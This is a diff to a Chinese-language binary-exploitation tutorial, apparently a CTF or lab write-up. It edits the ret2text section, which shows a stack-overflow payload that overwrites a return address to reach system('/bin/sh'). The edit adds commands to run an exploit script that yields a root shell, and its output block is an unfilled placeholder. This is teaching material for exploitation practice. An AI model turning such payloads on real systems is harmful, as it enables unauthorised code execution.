@@ -280,13 +280,23 @@ $2 = 0x6c                           ; ebp - buf = 0x6c
 
 payload 就是那 116 个字节：`b"A" * 0x70 + p32(0x0804863a)`。完整脚本见仓库里的 `exploits/ret2text.py`。
 
-**结果**：`id` → `uid=0(root)`，`evidence/verify_all.log` 中标记 `__PWNED_RET2TEXT__`。
 
-### 2.5 小结
+### 2.5 实践
 
-- **劫持 `ret` 就是劫持 `eip`**：栈上的返回地址是一个普通数据槽，溢出能改它，程序就会"跳"过去；
-- **参数天然对齐**：`movl $0x8048763,(%esp); call system` 是现成的调用序列，`call` 自己压返回地址，
-  `system` 看到的 `[esp+4]` 正好是 `"/bin/sh"`，不用再补占位返回地址。
+把上面推出来的两个数写进脚本，在容器的 `/work` 下运行：
+
+```bash
+$ python3 exploits/ret2text.py            # 交互模式：拿到 shell 后自己敲 id
+$ PROVE=1 python3 exploits/ret2text.py    # 自动执行 id 并校验结果
+```
+
+运行结果：
+
+```
+（把 PROVE=1 那次运行的输出贴在这里）
+```
+
+拿到 `uid=0(root)`，说明 `main` 的返回地址确实被改成了 `0x0804863a`，`system("/bin/sh")` 跑起来了。
 
 ## 3. ret2shellcode：让数据段变得可执行
 
